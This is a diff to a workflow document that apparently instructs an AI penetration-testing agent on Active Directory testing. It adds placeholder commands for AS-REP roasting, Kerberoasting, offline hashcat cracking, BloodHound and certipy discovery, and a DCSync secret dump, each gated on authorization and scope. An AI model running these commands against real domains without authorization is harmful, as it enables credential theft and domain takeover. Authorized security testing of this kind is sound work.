@@ -34,7 +34,34 @@ Use `query_graph` to reuse project recon, `kali_shell` for the documented sandbo
 | Verified local admin on an in-scope host | [AD Kill Chain](../skills/active_directory/ad_kill_chain.md), local-admin credential-access section | Impacket `impacket-secretsdump`, NetExec (`nxc`) |
 | Verified effective replication rights on the domain | [AD Kill Chain](../skills/active_directory/ad_kill_chain.md), DCSync section | `bhgraph` for candidate analysis; `impacket-secretsdump` for an authorized bounded proof |
 
-These references hold the commands and technical recipes; load the selected section instead of duplicating or running the full chain. Repository links are reference locations, not paths on a target. Apply this workflow's boundaries when a reference discusses broader actions: capture/relay and persistence remain excluded here.
+These references hold the full commands and technical recipes; use the selected section instead of running the full chain. You cannot load them yourself: `/skill <name>` is a chat command only the operator types. When the selected route needs a reference that is not already in the conversation, ask the operator to run it (for example `/skill kerberoasting`); the baseline commands below cover each route's first, bounded step until then. Repository links are reference locations, not paths on a target. Apply this workflow's boundaries when a reference discusses broader actions: capture/relay and persistence remain excluded here.
+
+### Baseline commands (from `kali_shell`; replace every `<PLACEHOLDER>`)
+
+Each block belongs to one row of the table above; run it only when that row's prerequisite is verified. Pick `<WORDLIST>` with the `wordlists` tool, never a guessed path.
+
+```bash
+# Reachable domain services, no credential: context, then a bounded user list
+nxc smb <DC_IP>
+nxc ldap <DC_IP> -u '' -p '' --users
+impacket-GetNPUsers '<DOMAIN>/' -dc-ip <DC_IP> -usersfile <USERS_FILE> -no-pass -format hashcat -outputfile asrep.hash
+
+# Valid domain credential: roastable service tickets
+impacket-GetUserSPNs '<DOMAIN>/<USER>:<PASSWORD>' -dc-ip <DC_IP> -request -outputfile kerberoast.hash
+
+# Authorized offline analysis (RC4 tickets: 18200 AS-REP, 13100 TGS-REP)
+hashcat -m 18200 asrep.hash <WORDLIST>
+hashcat -m 13100 kerberoast.hash <WORDLIST>
+
+# Collection permitted: the smallest BloodHound collection, analysed locally with bhgraph
+bloodhound-python -d <DOMAIN> -u <USER> -p '<PASSWORD>' -ns <DC_IP> -c DCOnly --zip
+
+# Reachable CA: AD-CS discovery
+certipy-ad find -u '<USER>@<DOMAIN>' -p '<PASSWORD>' -dc-ip <DC_IP> -vulnerable -stdout
+
+# Verified replication rights and authorization: a bounded DCSync proof of one named account
+impacket-secretsdump '<DOMAIN>/<USER>:<PASSWORD>@<DC_IP>' -just-dc-user '<TARGET_ACCOUNT>'
+```
 
 Rubeus and Mimikatz are not promised as prepackaged Windows binaries. This workflow uses the documented sandbox utilities above; it does not require uploading those Windows toolkits. A reference mentioning another utility does not establish its availability: check the current toolbox and installed image before using it.
 
